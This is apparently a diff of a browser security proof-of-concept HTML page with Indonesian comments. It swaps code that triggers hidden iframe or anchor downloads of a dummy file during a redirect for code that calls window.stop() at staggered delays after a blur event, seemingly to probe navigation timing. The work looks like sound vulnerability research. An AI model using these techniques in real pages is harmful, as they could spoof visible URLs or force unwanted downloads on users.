@@ -3,97 +3,51 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>PoC - Redirect + Download Non-Blocking</title>
+<title>PoC - window.stop() Chain</title>
 <style>
   body { font-family: sans-serif; padding: 16px; background: #f5f5f5; }
   .card { background: #fff; border-radius: 12px; padding: 16px; box-shadow: 0 1px 4px rgba(0,0,0,.1); }
-  button { width: 100%; padding: 16px; border: none; border-radius: 8px; background: #1a73e8; color: #fff; font-size: 16px; font-weight: 600; }
-  .log { background: #111; color: #0f0; font-family: monospace; font-size: 12px; padding: 12px; border-radius: 8px; white-space: pre-wrap; word-break: break-all; margin-top: 12px; }
+  .log { background: #111; color: #0f0; font-family: monospace; font-size: 12px; padding: 12px; border-radius: 8px; white-space: pre-wrap; word-break: break-all; max-height: 200px; overflow: auto; margin-top: 12px; }
 </style>
 </head>
 <body>
 
 <div class="card">
-  <h2>Redirect + Download (Non-Blocking)</h2>
-  <p>Klik tombol → coba redirect dulu, download nyusul tanpa nge-block navigasi.</p>
-  <button id="goBtn">Lanjutkan ke Google</button>
+  <h2>window.stop() Chain PoC</h2>
+  <p>Cara tes: paste URL Google ke omnibox (jangan Enter), tunggu blur, window.stop() jalan.</p>
   <div class="log" id="log"></div>
 </div>
 
 <script>
 (function () {
-  var TARGET = 'https://www.google.com/goto?url=CAESbwHEIkXXHMMbmMjsiht_J0Qb3S1qRfqU67xLYtsIDATPe5OeHNy5Q0jXITVJ-zkR2FeVBj-P5sv4X6wD3UyuKUKpJbwJ_RwShQvgiPyBvY1dHyoiLmamcSAOV7nPc792atF8QLrGfi0Q8ssGkPXc6g';
-  var SIZE = 200 * 1024;
-  var payload = 'data:application/octet-stream;base64,' + btoa('x'.repeat(SIZE));
-
   var logEl = document.getElementById('log');
   function log(msg) {
     logEl.textContent += msg + '\n';
   }
 
-  function triggerDownloadAnchor() {
-    try {
-      var a = document.createElement('a');
-      a.href = payload;
-      a.download = 'poc.bin';
-      a.style.display = 'none';
-      (document.body || document.documentElement).appendChild(a);
-      a.click();
-      a.remove();
-      log('download (anchor) triggered');
-    } catch (e) {
-      log('anchor error: ' + e.message);
-    }
-  }
+  var triggered = false;
 
-  function triggerDownloadIframe() {
-    try {
-      var iframe = document.createElement('iframe');
-      iframe.style.display = 'none';
-      iframe.src = payload;
-      (document.body || document.documentElement).appendChild(iframe);
-      log('download (iframe) triggered');
-    } catch (e) {
-      log('iframe error: ' + e.message);
-    }
-  }
+  window.addEventListener('blur', function () {
+    log('blur fired');
+    if (triggered) return;
+    triggered = true;
 
-  document.getElementById('goBtn').addEventListener('click', function () {
-    log('klik');
-
-    // ===== PILIH SALAH SATU PENDEKATAN =====
-
-    // PENDEKATAN 1: redirect dulu via location.replace, download via iframe
-    // location.replace(TARGET);
-    // setTimeout(triggerDownloadIframe, 0);
-
-    // PENDEKATAN 2: redirect dulu, download di pagehide
-    // window.addEventListener('pagehide', function () {
-    //   triggerDownloadAnchor();
-    // });
-    // location.href = TARGET;
-
-    // PENDEKATAN 3: meta refresh dulu, download nyusul
-    // triggerDownloadIframe();
-    // var meta = document.createElement('meta');
-    // meta.httpEquiv = 'refresh';
-    // meta.content = '0;url=' + TARGET;
-    // document.head.appendChild(meta);
-
-    // PENDEKATAN 4: window.open self + download iframe
-    // window.open(TARGET, '_self');
-    // setTimeout(triggerDownloadIframe, 0);
-
-    // PENDEKATAN 5: download via iframe dulu, baru redirect (kebalikan)
-    triggerDownloadIframe();
-    setTimeout(function () {
-      location.replace(TARGET);
-    }, 50);
-
+    // Coba beberapa delay buat cari timing pas navigasi udah mulai tapi belum commit
+    [50, 100, 200, 300].forEach(function (d) {
+      setTimeout(function () {
+        try {
+          window.stop();
+          log('window.stop() @' + d + 'ms');
+        } catch (e) {
+          log('stop error: ' + e.message);
+        }
+      }, d);
+    });
   });
 
   log('Origin: ' + location.origin);
-  log('Siap.');
+  log('Href: ' + location.href);
+  log('Siap. Paste URL ke omnibox, jangan Enter.');
 })();
 </script>
 
